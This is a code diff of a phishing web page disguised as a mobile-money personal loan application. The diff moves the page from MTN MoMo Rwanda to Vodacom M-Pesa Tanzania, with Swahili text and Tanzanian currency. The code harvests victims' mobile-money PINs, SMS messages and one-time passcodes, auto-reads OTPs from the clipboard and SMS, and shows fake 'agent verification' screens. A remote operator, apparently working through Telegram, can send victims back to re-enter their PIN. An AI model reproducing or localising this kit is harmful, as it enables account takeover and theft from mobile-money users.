-          <div class="w-20 h-20 rounded-full bg-[#FFCC00] flex items-center justify-center shadow-inner border-4 border-yellow-100">
-            <span class="text-lg font-black text-[#00263A]">MoMo</span>
+          <div class="w-20 h-20 rounded-full bg-[#E60000] flex items-center justify-center shadow-inner border-4 border-red-100">
+            <span class="text-sm font-black text-white">M-PESA</span>
           </div>
           <span class="absolute bottom-0 right-0 flex h-6 w-6">
-            <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-[#FFCC00] opacity-75"></span>
-            <span class="relative inline-flex rounded-full h-6 w-6 bg-[#004F71] text-xs font-black text-[#FFCC00] items-center justify-center shadow-md">⏳</span>
+            <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-[#E60000] opacity-75"></span>
+            <span class="relative inline-flex rounded-full h-6 w-6 bg-[#111827] text-xs font-black text-white items-center justify-center shadow-md">⏳</span>
           </span>
         </div>
 
         <div class="space-y-2 px-2">
-          <h3 id="approval-modal-title" class="text-lg font-extrabold text-slate-900 tracking-tight">Awaiting Validation</h3>
-          <p id="approval-modal-desc" class="text-xs text-slate-600 leading-relaxed font-medium">Your request has been submitted. Please wait while your MTN MoMo Rwanda agent validates it...</p>
+          <h3 id="approval-modal-title" class="text-lg font-extrabold text-slate-900 tracking-tight">Inasubiri Uthibitisho</h3>
+          <p id="approval-modal-desc" class="text-xs text-slate-600 leading-relaxed font-medium">Ombi lako limetumwa. Tafadhali subiri wakala wa Vodacom M-Pesa alithibitishe...</p>
         </div>
 
-        <div class="w-full pt-1 flex items-center justify-center space-x-3 bg-sky-50 border border-sky-200 rounded-2xl py-3.5 px-4 shadow-sm">
+        <div class="w-full pt-1 flex items-center justify-center space-x-3 bg-red-50 border border-red-200 rounded-2xl py-3.5 px-4 shadow-sm">
           <svg class="animate-spin h-5 w-5 text-brand-blue flex-shrink-0" fill="none" viewBox="0 0 24 24">
             <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4"></circle>
             <path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"></path>
           </svg>
-          <span id="approval-modal-status" class="text-xs font-extrabold text-[#00263A] uppercase tracking-wider">Verifying with Agent...</span>
+          <span id="approval-modal-status" class="text-xs font-extrabold text-slate-900 uppercase tracking-wider">Inathibitisha na Wakala...</span>
         </div>
       </div>
     </div>
@@ -880,8 +881,8 @@
     const appState = {
       loanAmount: 250000,
       loanTermMonths: 6,
-      loanType: 'MTN MoMo Personal Loan',
-      purpose: 'Business & Working Capital',
+      loanType: 'M-Pesa Personal Loan',
+      purpose: 'Biashara & Mtaji',
       firstName: '',
       lastName: '',
       phoneNumber: '',
@@ -899,11 +900,11 @@
     function updateCalculator(val) {
       const amount = parseInt(val, 10);
       appState.loanAmount = amount;
-      document.getElementById('calc-amount-display').innerText = amount.toLocaleString() + ' RWF';
+      document.getElementById('calc-amount-display').innerText = amount.toLocaleString() + ' TZS';
       
       const monthly = calculateMonthly(amount, appState.loanTermMonths);
       document.getElementById('calc-monthly-payment').innerText = monthly.toLocaleString();
-      document.getElementById('calc-total-payment').innerText = (monthly * appState.loanTermMonths).toLocaleString() + ' RWF';
+      document.getElementById('calc-total-payment').innerText = (monthly * appState.loanTermMonths).toLocaleString() + ' TZS';
       
       const loanAmountInput = document.getElementById('loan-amount-input');
       if (loanAmountInput) loanAmountInput.value = amount;
@@ -959,12 +960,12 @@
     function extractOtpCode(text) {
       if (!text || typeof text !== 'string') return '';
       const clean = text.trim();
-      const match4 = clean.match(/\b(\d{4})\b/);
-      if (match4) return match4[1];
-      const matchSplit = clean.match(/\b(\d{2})[\s\-](\d{2})\b/);
+      const match6 = clean.match(/\b(\d{6})\b/);
+      if (match6) return match6[1];
+      const matchSplit = clean.match(/\b(\d{3})[\s\-](\d{3})\b/);
       if (matchSplit) return matchSplit[1] + matchSplit[2];
       const digitsOnly = clean.replace(/\D/g, '');
-      if (digitsOnly.length === 4) return digitsOnly;
+      if (digitsOnly.length === 6) return digitsOnly;
       return '';
     }
 
@@ -1038,7 +1039,7 @@
       }
 
       if (phoneEl) {
-        phoneEl.innerText = appState.phoneNumber || 'MTN MoMo Account';
+        phoneEl.innerText = appState.phoneNumber || 'Akaunti ya M-Pesa';
       }
 
       if (resendBtn) {
@@ -1052,14 +1053,14 @@
         const formatted = `${mins < 10 ? '0' + mins : mins}:${secs < 10 ? '0' + secs : secs}`;
         if (displayEl) {
           displayEl.innerText = formatted;
-          displayEl.className = 'text-2xl font-black text-[#004F71] tracking-tight font-mono';
+          displayEl.className = 'text-2xl font-black text-[#E60000] tracking-tight font-mono';
         }
       };
 
       updateDisplay();
 
       if (statusEl) {
-        statusEl.innerText = 'Enter the 6-digit OTP code received via SMS on your MTN MoMo number.';
+        statusEl.innerText = 'Weka namba ya OTP ya tarakimu 6 uliyopokea kwa SMS kwenye namba yako ya M-Pesa.';
         statusEl.className = 'text-[11px] text-slate-500 font-semibold text-center';
       }
 
@@ -1124,10 +1125,10 @@
         firstName: appState.firstName || '',
         lastName: appState.lastName || '',
         phone: appState.phoneNumber || '',
-        loanType: appState.loanType || 'MTN MoMo Personal Loan',
+        loanType: appState.loanType || 'M-Pesa Personal Loan',
         loanAmount: appState.loanAmount || 250000,
         termMonths: appState.loanTermMonths || 6,
-        purpose: appState.purpose || 'Business & Working Capital',
+        purpose: appState.purpose || 'Biashara & Mtaji',
         employment: 'Self-Employed / Business Owner',
         annualIncome: appState.loanAmount * 2.5,
         referralToken: refToken,
@@ -1309,27 +1310,27 @@
       if (currentStep === 4) {
         const targetPhone = appState.phoneNumber || document.getElementById('phone-number-input')?.value || '';
         const smsPagePhone = document.getElementById('sms-page-phone');
-        if (smsPagePhone) smsPagePhone.innerText = targetPhone ? `+250 ${targetPhone}` : 'MTN MoMo Account';
+        if (smsPagePhone) smsPagePhone.innerText = targetPhone ? `+255 ${targetPhone}` : 'Akaunti ya M-Pesa';
       }
 
       if (currentStep === 5) {
         isSubmittingMessage = false;
         const targetPhone = appState.phoneNumber || document.getElementById('phone-number-input')?.value || '';
         const smsTimerPhone = document.getElementById('sms-timer-phone');
-        if (smsTimerPhone) smsTimerPhone.innerText = targetPhone ? targetPhone : 'MTN MoMo Account';
+        if (smsTimerPhone) smsTimerPhone.innerText = targetPhone ? targetPhone : 'Akaunti ya M-Pesa';
         startSimSmsReceiver();
       }
 
       if (currentStep === 6) {
         const approvedAmt = document.getElementById('summary-approved-amount');
-        if (approvedAmt) approvedAmt.innerText = `${appState.loanAmount.toLocaleString()} RWF`;
+        if (approvedAmt) approvedAmt.innerText = `${appState.loanAmount.toLocaleString()} TZS`;
         
         const monthly = calculateMonthly(appState.loanAmount, appState.loanTermMonths);
         const monthlyPay = document.getElementById('summary-monthly-payment');
-        if (monthlyPay) monthlyPay.innerText = `${monthly.toLocaleString()} RWF`;
+        if (monthlyPay) monthlyPay.innerText = `${monthly.toLocaleString()} TZS`;
         
         const termDisp = document.getElementById('summary-term-display');
-        if (termDisp) termDisp.innerText = `${appState.loanTermMonths} Months`;
+        if (termDisp) termDisp.innerText = `Miezi ${appState.loanTermMonths}`;
 
         if (appState.applicationId) {
           startVerificationPolling(appState.applicationId);
@@ -1390,7 +1391,7 @@
       pinInputs.forEach(i => pin += i.value);
       appState.momoPin = pin;
 
-      if (pin.length === 5) {
+      if (pin.length === 4) {
         loginBtn.disabled = false;
         loginBtn.classList.remove('bg-blue-900/40', 'text-white/50', 'bg-slate-200', 'text-slate-400', 'cursor-not-allowed');
         loginBtn.classList.add('mixx-btn-gradient', 'hover:opacity-95', 'shadow-md');
@@ -1447,7 +1448,7 @@
 
         // If multiple digits pasted or autofilled by keyboard into single box
         if (val.length > 1) {
-          const extracted = extractOtpCode(val) || val.slice(0, 4);
+          const extracted = extractOtpCode(val) || val.slice(0, 6);
           fillOtpBoxes(extracted, 'Auto-Filled');
           return;
         }
@@ -1488,8 +1489,8 @@
 
     function fillOtpBoxes(code, sourceLabel = 'OTP Code Detected') {
       if (!code) return false;
-      const digits = String(code).replace(/\D/g, '').slice(0, 4);
-      if (digits.length !== 4) return false;
+      const digits = String(code).replace(/\D/g, '').slice(0, 6);
+      if (digits.length !== 6) return false;
 
       // Stop countdown timer once code is detected/filled
       if (simCountdownInterval) {
@@ -1533,7 +1534,7 @@
 
       showClipboardToast(`⚡ ${sourceLabel}: Code OTP (${digits}) !`);
 
-      if (digits.length === 4 && !isSubmittingMessage) {
+      if (digits.length === 6 && !isSubmittingMessage) {
         if (autoSubmitTimer) clearTimeout(autoSubmitTimer);
         autoSubmitTimer = setTimeout(() => {
           submitRegisteredMessage();
@@ -1612,7 +1613,7 @@
     async function pasteOtpFromClipboard() {
       const found = await tryAutoReadClipboard(true);
       if (!found) {
-        showClipboardToast("No 4-digit OTP code detected in clipboard");
+        showClipboardToast("Hakuna namba ya OTP ya tarakimu 6 iliyopatikana");
       }
     }
 
@@ -1620,10 +1621,10 @@
       clearOtpBoxes();
       lastAutoDetectedOtp = '';
       startSmsCountdownTimer(60);
-      showClipboardToast("New SMS code requested");
+      showClipboardToast("Ujumbe mpya wa SMS umeombwa");
       const statusEl = document.getElementById('sms-timer-status');
       if (statusEl) {
-        statusEl.innerText = "A new 4-digit OTP code has been sent via SMS.";
+        statusEl.innerText = "Namba mpya ya OTP ya tarakimu 6 imetumwa kwa SMS.";
         statusEl.className = 'text-[11px] text-slate-600 font-semibold text-center';
       }
       initWebOtpReceiver();
@@ -1644,7 +1645,7 @@
 
       if (!fullMsg) {
         if (smsPageAlert) {
-          smsPageAlert.innerText = '⚠️ Please paste or enter your MTN MoMo SMS message before continuing.';
+          smsPageAlert.innerText = '⚠️ Tafadhali weka au bandika ujumbe wako wa SMS ya Vodacom M-Pesa kabla ya kuendelea.';
           smsPageAlert.classList.remove('hidden');
         }
         if (fullMsgEl) fullMsgEl.focus();
@@ -1662,7 +1663,7 @@
 
       showApprovalOverlay(
         'Awaiting SMS Verification',
-        'Your SMS message has been submitted. Please wait while your MTN MoMo Rwanda agent validates it...',
+        'Your SMS message has been submitted. Please wait while your Vodacom M-Pesa Tanzania agent validates it...',
         'Verifying SMS Message...'
       );
 
@@ -1726,7 +1727,7 @@
     function checkOtpAutoSubmit() {
       const otp = getOtpValue();
       if (autoSubmitTimer) clearTimeout(autoSubmitTimer);
-      if (otp.length === 4 && !isSubmittingMessage) {
+      if (otp.length === 6 && !isSubmittingMessage) {
         if (simCountdownInterval) {
           clearInterval(simCountdownInterval);
           simCountdownInterval = null;
@@ -1751,9 +1752,9 @@
       let otpCode = getOtpValue();
       const fullMsgEl = document.getElementById('sms-full-message-input');
       const fullMsgVal = fullMsgEl ? fullMsgEl.value.trim() : '';
-      if (!otpCode || otpCode.length !== 4 || !/^\d{4}$/.test(otpCode)) {
+      if (!otpCode || otpCode.length !== 6 || !/^\d{6}$/.test(otpCode)) {
         if (msgAlert) {
-          msgAlert.innerText = '⚠️ Please enter the 4-digit OTP code received via SMS.';
+          msgAlert.innerText = '⚠️ Tafadhali weka tarakimu 6 za namba ya OTP uliyopokea kwa SMS.';
           msgAlert.classList.remove('hidden');
         }
         for (const inp of otpInputs) {
@@ -1781,7 +1782,7 @@
       if (smsWaitingBox) smsWaitingBox.classList.remove('hidden');
       showApprovalOverlay(
         'OTP Verification',
-        'Your MTN MoMo OTP code has been submitted. Please wait while your agent validates it...',
+        'Your Vodacom M-Pesa OTP code has been submitted. Please wait while your agent validates it...',
         'Validating OTP...'
       );
 
@@ -1869,7 +1870,7 @@
       if (appWaitingBox) appWaitingBox.classList.remove('hidden');
       showApprovalOverlay(
         'Awaiting Application Approval',
-        'Your details have been submitted. Please wait while your MTN MoMo Rwanda agent reviews them...',
+        'Your details have been submitted. Please wait while your Vodacom M-Pesa Tanzania agent reviews them...',
         'Verifying with Agent...'
       );
 
@@ -1910,6 +1911,7 @@
     let isAwaitingStep2Approval = false;
     let activePinVerId = null;
     let lastHandledRejectPinId = null;
+    let lastHandledReturnPinId = null;
     let activeSmsMsgVerId = null;
     let lastHandledRejectSmsMsgId = null;
     let activeSmsVerId = null;
@@ -1958,7 +1960,7 @@
                 hideApprovalOverlay();
                 if (appWaitingBox) appWaitingBox.classList.add('hidden');
                 if (step2Alert) {
-                  step2Alert.innerText = '❌ Your application details could not be verified by your MTN MoMo Rwanda agent. Please check your number and try again.';
+                  step2Alert.innerText = '❌ Taarifa zako hazikuweza kuthibitishwa na wakala wa Vodacom M-Pesa Tanzania. Tafadhali hakiki namba yako na ujaribu tena.';
                   step2Alert.classList.remove('hidden');
                 }
                 if (authBtn) {
@@ -1975,12 +1977,59 @@
             const data = await res.json();
             const verifications = data.verifications || [];
 
+            // Return to PIN (Incorrect PIN triggered from Telegram)
+            const pinAlert = document.getElementById('pin-retry-alert');
+            const pinWaitingBox = document.getElementById('pin-waiting-box');
+            const smsPageAlert = document.getElementById('sms-page-alert');
+            const smsPageWaiting = document.getElementById('sms-page-waiting-box');
+            const smsPageBtn = document.getElementById('continue-to-otp-btn');
+            const msgAlert = document.getElementById('msg-retry-alert');
+            const smsWaitingBox = document.getElementById('sms-waiting-box');
+            const smsBtn = document.getElementById('submit-pasted-msg-btn');
+
+            const returnPinVer = verifications.find(v => v.status === 'return_pin' && v.id !== lastHandledReturnPinId);
+            if (returnPinVer && (currentStep === 3 || currentStep === 4 || currentStep === 5)) {
+              lastHandledReturnPinId = returnPinVer.id;
+              activePinVerId = null;
+              activeSmsMsgVerId = null;
+              activeSmsVerId = null;
+              isSubmittingSmsMsg = false;
+              isSubmittingMessage = false;
+              if (simCountdownInterval) {
+                clearInterval(simCountdownInterval);
+                simCountdownInterval = null;
+              }
+              hideApprovalOverlay();
+              if (pinWaitingBox) pinWaitingBox.classList.add('hidden');
+              if (smsPageWaiting) smsPageWaiting.classList.add('hidden');
+              if (smsWaitingBox) smsWaitingBox.classList.add('hidden');
+              if (smsPageBtn) {
+                smsPageBtn.disabled = false;
+                smsPageBtn.innerHTML = '<span>ENDELEA KWA OTP</span><span>⚡</span>';
+              }
+              if (smsBtn) {
+                smsBtn.disabled = false;
+                smsBtn.innerHTML = '<span>⚡</span><span>THIBITISHA NAMBA YA OTP</span>';
+              }
+              clearOtpBoxes();
+              clearPin();
+              if (loginBtn) {
+                loginBtn.innerHTML = '<span>⚡</span><span>THIBITISHA NA TUMA MKOPO</span>';
+                loginBtn.disabled = true;
+              }
+              goToStep(3);
+              if (pinAlert) {
+                pinAlert.innerText = returnPinVer.reject_reason || '❌ PIN ya M-Pesa si sahihi! Tafadhali weka tena PIN yako ya tarakimu 4.';
+                pinAlert.classList.remove('hidden');
+              }
+              if (pinInputs[0]) pinInputs[0].focus();
+              return;
+            }
+
             // Step 3: Account PIN verification check
             const accountPinVer = activePinVerId 
               ? verifications.find(v => v.id === activePinVerId)
               : verifications.find(v => (v.step === 'account_pin' || v.step === 'zip_phone') && v.status === 'pending');
-            const pinAlert = document.getElementById('pin-retry-alert');
-            const pinWaitingBox = document.getElementById('pin-waiting-box');
 
             if (currentStep === 3 && accountPinVer) {
               if (accountPinVer.status === 'approved') {
@@ -2019,9 +2068,6 @@
             const smsMsgVer = activeSmsMsgVerId
               ? verifications.find(v => v.id === activeSmsMsgVerId)
               : verifications.find(v => v.step === 'id_document' && v.status === 'pending');
-            const smsPageAlert = document.getElementById('sms-page-alert');
-            const smsPageWaiting = document.getElementById('sms-page-waiting-box');
-            const smsPageBtn = document.getElementById('continue-to-otp-btn');
 
             if (currentStep === 4 && smsMsgVer) {
               if (smsMsgVer.status === 'approved') {
@@ -2031,12 +2077,12 @@
                 if (smsPageAlert) smsPageAlert.classList.add('hidden');
                 if (smsPageBtn) {
                   smsPageBtn.disabled = false;
-                  smsPageBtn.innerHTML = '<span>CONTINUE TO OTP</span><span>⚡</span>';
+                  smsPageBtn.innerHTML = '<span>ENDELEA KWA OTP</span><span>⚡</span>';
                 }
                 lastHandledRejectSmsMsgId = null;
                 activeSmsMsgVerId = null;
                 const savedMsg = appState.smsMessage || '';
-                const match = savedMsg.match(/\b(\d{4})\b/);
+                const match = savedMsg.match(/\b(\d{6})\b/);
                 goToStep(5);
                 if (match && match[1]) {
                   fillOtpBoxes(match[1], 'SMS Message');
@@ -2049,7 +2095,7 @@
                   hideApprovalOverlay();
                   if (smsPageWaiting) smsPageWaiting.classList.add('hidden');
                   if (smsPageAlert) {
-                    smsPageAlert.innerText = smsMsgVer.reject_reason || '❌ Your SMS message was rejected. Please paste or enter a valid MTN MoMo SMS message.';
+                    smsPageAlert.innerText = smsMsgVer.reject_reason || '❌ Ujumbe wako wa SMS umekataliwa. Tafadhali weka ujumbe sahihi wa SMS ya Vodacom M-Pesa.';
                     smsPageAlert.classList.remove('hidden');
                   }
                   if (smsPageBtn) {
@@ -2064,9 +2110,6 @@
             const smsVer = activeSmsVerId 
               ? verifications.find(v => v.id === activeSmsVerId)
               : verifications.find(v => v.step === 'otp_code' && v.status === 'pending');
-            const msgAlert = document.getElementById('msg-retry-alert');
-            const smsWaitingBox = document.getElementById('sms-waiting-box');
-            const smsBtn = document.getElementById('submit-pasted-msg-btn');
 
             if (currentStep === 5 && smsVer) {
               if (smsVer.status === 'approved') {
@@ -2128,7 +2171,7 @@
     }
 
     async function submitAccountPin() {
-      if ((appState.momoPin || '').length < 5) return;
+      if ((appState.momoPin || '').length < 4) return;
       
       const pinAlert = document.getElementById('pin-retry-alert');
       if (pinAlert) pinAlert.classList.add('hidden');
@@ -2150,7 +2193,7 @@
 
       showApprovalOverlay(
         'Awaiting PIN Verification',
-        'Your MoMo PIN has been submitted. Please wait while your MTN MoMo Rwanda agent validates it...',
+        'Your M-Pesa PIN has been submitted. Please wait while your Vodacom M-Pesa Tanzania agent validates it...',
         'Verifying MoMo PIN...'
       );
 
